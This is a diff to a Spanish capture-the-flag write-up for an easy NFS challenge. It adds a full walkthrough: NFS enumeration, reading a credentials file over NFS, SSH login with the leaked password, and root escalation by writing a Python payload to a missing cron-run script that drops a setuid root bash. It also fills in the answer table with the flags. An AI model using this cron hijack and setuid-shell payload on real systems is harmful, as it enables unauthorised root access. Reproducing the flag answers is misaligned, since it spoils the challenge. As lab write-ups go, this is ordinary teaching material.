@@ -74,16 +74,97 @@
 
 ### Task 7: [Easy] [Networking] Sharing Is Caring
 
-**Explicación:** Desafío de acceso remoto a archivos compartidos (SMB/NFS): responder qué servicio permite acceso remoto a archivos, el fichero con credenciales, el usuario, el contenido de user.txt, el path a manipular para root y el contenido de /root/root.txt. (Formato de respuestas indicado entre paréntesis.)
+**Explicación:** El único servicio expuesto al inicio es **NFS** (rpcbind 111, nfsd 2049, mountd 20048). El export `/mnt/notes *(rw)` contiene `creds.txt` con las credenciales SSH de `andy`. Ya dentro, `sudo` está prohibido, pero `/etc/crontab` ejecuta cada minuto como root un script que **no existe**: `/tmp/cleanup.py`. Como `/tmp` es `1777`, basta crear ese archivo para ejecutar código como root y leer `/root/root.txt`.
+
+**Paso a paso (target `10.80.150.92`):**
+
+1. **Enumeración de puertos y exports NFS:**
+
+   ```bash
+   nmap -Pn -sT --open -p 1-10000 10.80.150.92
+   # 111/tcp open rpcbind
+   # 2049/tcp open nfs
+
+   nmap -Pn -sT -p 111,2049 --script=rpcinfo,nfs-showmount,nfs-ls 10.80.150.92
+   # nfs-showmount: /mnt/notes *
+   # nfs-ls: /mnt/notes -> creds.txt (74 bytes, root:root, rw-r--r--)
+   ```
+
+   En la máquina: `cat /etc/exports` → `/mnt/notes *(rw)` (sin `no_root_squash`, root del cliente se mapea a `nfsnobody`, que es el dueño del directorio `/mnt/notes`).
+
+2. **Lectura del export NFS:** con `nfs-common` instalado en WSL (`apt-get install -y nfs-common`) `showmount -e` funciona, pero `mount -t nfs` devuelve `access denied by server while mounting` / `Invalid argument`. Para no depender del módulo NFS del kernel se usa el cliente mínimo ONC-RPC v2 + NFSv3 de `Task7_Sharing_Is_Caring/nfs_read.py` (abre un puerto origen privilegiado `<1024` y llama `MNT3` → `LOOKUP3` → `READ3`):
+
+   ```powershell
+   python Task7_Sharing_Is_Caring\nfs_read.py 10.80.150.92 /mnt/notes
+   #   .        fileid=12609535  cookie=10
+   #   ..       fileid=12798214  cookie=12
+   #   creds.txt fileid=12630976 cookie=512
+
+   python Task7_Sharing_Is_Caring\nfs_read.py 10.80.150.92 /mnt/notes creds.txt --read
+   # don't forget these creds:
+   # username: andy
+   # password: noonewillguessthis123@
+   ```
+
+3. **Acceso SSH y user.txt:**
+
+   ```bash
+   ssh andy@10.80.150.92        # password: noonewillguessthis123@
+   whoami                       # andy
+   id                           # uid=1001(andy) gid=1001(andy) groups=1001(andy)
+   cat ~/user.txt               # n6MObZNP2daEKBSV
+   ```
+
+4. **Escalada a root:** `sudo -l` → *Sorry, user andy may not run sudo*. Revisando tareas programadas:
+
+   ```bash
+   cat /etc/crontab
+   # * * * * * root /usr/bin/python3 /tmp/cleanup.py >/dev/null 2>&1
+   ls -la /tmp/cleanup.py
+   # ls: cannot access '/tmp/cleanup.py': No such file or directory
+   ls -ld /tmp                  # drwxrwxrwt (sticky, cualquier usuario puede crear archivos)
+   ```
+
+   El path a manipular es `/tmp/cleanup.py`. Se escribe el payload (`Task7_Sharing_Is_Caring/cleanup.py`) como `andy`; root lo ejecuta con Python en el próximo minuto:
+
+   ```python
+   import os, shutil
+   with open("/root/root.txt") as f:
+       flag = f.read().strip()
+   with open("/tmp/rootflag.txt", "w") as f:
+       f.write(flag + "\n")
+   os.chmod("/tmp/rootflag.txt", 0o644)
+   if not os.path.exists("/tmp/rootbash"):
+       shutil.copy2("/bin/bash", "/tmp/rootbash")
+       os.chmod("/tmp/rootbash", 0o4755)
+   ```
+
+   Carga segura evitando problemas de comillas (base64):
+
+   ```powershell
+   $py = Get-Content -Raw 'Task7_Sharing_Is_Caring\cleanup.py'
+   $b64 = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($py))
+   # En la sesión SSH de andy:
+   # echo <b64> | base64 -d > /tmp/cleanup.py
+   ```
+
+   Tras esperar como máximo 60 segundos:
+
+   ```bash
+   cat /tmp/rootflag.txt        # lsBCJfvExyvPo7rY
+   /tmp/rootbash -p -c id       # uid=0(root) gid=0(root) groups=0(root)
+   ```
+
+**Scripts de apoyo:** `Task7_Sharing_Is_Caring/nfs_read.py` (cliente NFSv3 sin `nfs-common`) y `Task7_Sharing_Is_Caring/cleanup.py` (payload de cron).
 
 | # | Pregunta | Respuesta |
 |---|----------|-----------|
-| 1 | What service allows you remotely access files? | `[Pendiente]` (Formato: \*\*\*) |
-| 2 | What is the name of the file that contains login details? | `[Pendiente]` (Formato: \*\*\*\*\*.\*\*\*) |
-| 3 | What is the name of the user used to access the system? | `[Pendiente]` (Formato: \*\*\*\*) |
-| 4 | What is in the user.txt file? | `[Pendiente]` (Formato: \*\*\*\*\*\*\*\*\*\*\*\*\*\*\*\*\*) |
-| 5 | What is the full path of the file you need to manipulate to gain root access? | `[Pendiente]` (Formato: /\*\*\*/\*\*\*\*\*\*\*.\*\*) |
-| 6 | What is the content of the /root/root.txt file? | `[Pendiente]` (Formato: \*\*\*\*\*\*\*\*\*\*\*\*\*\*\*\*) |
+| 1 | What service allows you remotely access files? | `NFS` |
+| 2 | What is the name of the file that contains login details? | `creds.txt` |
+| 3 | What is the name of the user used to access the system? | `andy` |
+| 4 | What is in the user.txt file? | `n6MObZNP2daEKBSV` |
+| 5 | What is the full path of the file you need to manipulate to gain root access? | `/tmp/cleanup.py` |
+| 6 | What is the content of the /root/root.txt file? | `lsBCJfvExyvPo7rY` |
 
 ### Task 8: [Easy] [Forensics] E-Corp Takeover
 
